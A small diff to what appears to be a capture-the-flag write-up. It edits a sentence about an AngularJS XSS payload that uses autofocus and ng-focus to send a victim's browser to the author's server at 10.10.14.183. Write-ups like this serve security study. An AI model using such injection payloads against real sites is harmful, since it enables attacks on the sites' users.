@@ -144,7 +144,9 @@ I can modify `ng-click` to `ng-focus` to make it trigger on focus
 <span tabindex="-1" autofocus ng-focus="$event.view.location='http://10.10.14.183/test.txt'">DefoNotXSS</span>
 ```
 
-Ill adapt the payload to reach out to my webserver using `ng-focus` 
+Ill adapt the payload to reach out to my webserver using `ng-focus` and also using autofocus to make this more reliable
+
+
 
 
 
